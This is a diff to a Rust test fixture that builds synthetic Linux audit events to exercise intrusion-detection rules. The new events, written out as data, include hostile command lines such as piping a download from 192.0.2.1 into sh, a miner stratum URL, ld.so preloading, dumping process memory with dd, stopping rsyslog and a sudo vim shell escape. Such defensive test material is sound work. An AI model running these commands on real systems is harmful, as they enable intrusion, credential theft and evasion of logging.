@@ -6,6 +6,47 @@ pub(crate) const PARENT: &str = r#"{"ID":"100.000:1","SYSCALL":{"arch":"0xc00000
 /// A file created in /tmp (module 36, EventID 11), as Laurel writes it.
 pub(crate) const CREATED: &str = r#"{"ID":"100.000:20","SYSCALL":{"arch":"0xc000003e","syscall":257,"success":"yes","exit":3,"items":2,"ppid":500,"pid":501,"auid":1000,"uid":0,"ses":3,"comm":"cp","exe":"/usr/bin/cp","key":"tactic_exec_file_drop","ARGV":["0xffffff9c","0x55","0x241","0x1b6"],"ARCH":"x86_64","SYSCALL":"openat","PID":{"EVENT_ID":"100.000:2"},"PPID":{"EVENT_ID":"100.000:1"},"SPAWNED_BY":{"EVENT_ID":"100.000:1","pid":500,"comm":"bash","exe":"/usr/bin/bash"}},"CWD":{"cwd":"/tmp"},"PATH":[{"item":0,"name":"/tmp/","inode":1,"dev":"00:2a","mode":"0o41777","nametype":"PARENT"},{"item":1,"name":"/tmp/amod-none","inode":77,"dev":"00:2a","mode":"0o100644","nametype":"CREATE"}],"PROCTITLE":{"ARGV":["cp","a","/tmp/amod-none"]}}"#;
 
+/// Events that the detections over program starts and files look for (detect/exec.rs, files.rs), each of them once.
+fn detected() -> Vec<String> {
+    // a program start: process, parent, programs, arguments, more fields of SYSCALL
+    let mut n = 0;
+    let mut start = |pid: u32, ppid: u32, exe: &str, parent: &str, argv: &str, more: &str| {
+        n += 1;
+        PARENT.replace("100.000:1\"", &format!("200.{:03}:{}\"", n, n)).replace("\"pid\":500,", &format!("\"pid\":{},", pid))
+            .replace("\"ppid\":1,", &format!("\"ppid\":{},", ppid)).replace("/usr/bin/bash", exe)
+            .replace("[\"bash\",\"-c\",\"echo \\\"hi\\\" \\\\ خ\\t\"]", argv)
+            .replace("\"UID\":\"root\"", &format!("\"SPAWNED_BY\":{{\"EVENT_ID\":\"200.000:0\",\"pid\":{},\"comm\":\"x\",\"exe\":\"{}\",\"pid\":{}}},{}\"UID\":\"root\"",
+                                                 ppid, parent, ppid, more))
+    };
+    let (bash, sudo) = ("/usr/bin/bash", "/usr/bin/sudo");
+    let mut v = vec![
+        start(601, 600, "/tmp/x", bash, r#"["x","-o","stratum%2btcp://192.0.2.1:3333"]"#, ""),
+        start(602, 600, "/usr/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2", bash, r#"["ld.so","--preload","/tmp/x.so","/usr/bin/true"]"#, ""),
+        start(603, 610, "/usr/bin/dash", "/usr/bin/java", r#"["sh","-c","id"]"#, "\"LABELS\":[\"app_server\"],").replace("\"auid\":1000", "\"auid\":4294967295"),
+        start(604, 600, "/usr/sbin/lvm", bash, r#"["lvremove","-f","vg/s"]"#, ""),
+        start(605, 600, bash, bash, r#"["bash","-c","curl -s http://192.0.2.1/a | sh"]"#, ""),
+        start(607, 606, "/usr/bin/curl", bash, r#"["curl","http://192.0.2.1/a"]"#, ""),
+        start(608, 606, bash, bash, r#"["bash"]"#, ""),
+        CREATED.replace("/usr/bin/cp", "/usr/bin/curl").replace("100.000:20", "200.008:20"),
+        start(609, 600, "/tmp/amod-none", bash, r#"["./amod-none"]"#, ""),
+        start(610, 600, "/usr/bin/systemctl", bash, r#"["systemctl","stop","rsyslog"]"#, ""),
+        start(611, 600, "/usr/bin/ssh", bash, r#"["ssh","-l","u","192.0.2.1"]"#, ""),
+        start(612, 600, "/usr/bin/ssh-add", bash, r#"["ssh-add","-l"],"ENV":{"SSH_AUTH_SOCK":"/run/user/1001/ssh"}"#, ""),
+        start(613, 600, "/usr/bin/dd", bash, r#"["dd","if=/proc/812/mem","of=x"]"#, ""),
+        start(614, 600, sudo, bash, r#"["sudo","vim","f"]"#, ""),
+        start(615, 614, "/usr/bin/vim.basic", sudo, r#"["vim","f"]"#, ""),
+        start(616, 615, bash, "/usr/bin/vim.basic", r#"["/bin/bash"]"#, ""),
+        start(617, 600, "/tmp/id", bash, r#"["id"]"#, ""),
+        // a rename to a hidden name, and one that failed
+        CREATED.replace("\"SYSCALL\":\"openat\"", "\"SYSCALL\":\"rename\"").replace("/tmp/amod-none", "/tmp/.amod-none"),
+        CREATED.replace("\"SYSCALL\":\"openat\"", "\"SYSCALL\":\"rename\"").replace("/tmp/amod-none", "/tmp/.amod-none").replace("\"success\":\"yes\"", "\"success\":\"no\""),
+    ];
+    for c in ["whoami", "uname", "hostname", "ps", "ss", "lsmod", "mount", "last", "lscpu"] {
+        v.push(start(620, 600, &format!("/usr/bin/{}", c), bash, &format!("[\"{}\"]", c), ""));
+    }
+    v
+}
+
 /// Lines built from PARENT by text substitution: children of it, unusual values, broken lines.
 pub(crate) fn corpus() -> Vec<Vec<u8>> {
     let child = PARENT.replace("100.000:1\",\"SYSCALL", "100.000:2\",\"SYSCALL")
@@ -75,7 +116,9 @@ pub(crate) fn corpus() -> Vec<Vec<u8>> {
         open.replace("\"uid\":0", "\"uid\":33,\"UID\":\"www-data\""),
     ];
     // the same lines once more: the second time every reference is in the cache
-    v.extend(v.clone());
+    let again = v.clone();
+    v.extend(detected());
+    v.extend(again);
     let mut out: Vec<Vec<u8>> = v.into_iter().map(String::into_bytes).collect();
     out.push(b"{\"ID\":\"1.0:1\",\"S\":\"\xff\xfe\"}".to_vec()); // invalid UTF-8
     out.push(b"\xff".to_vec());
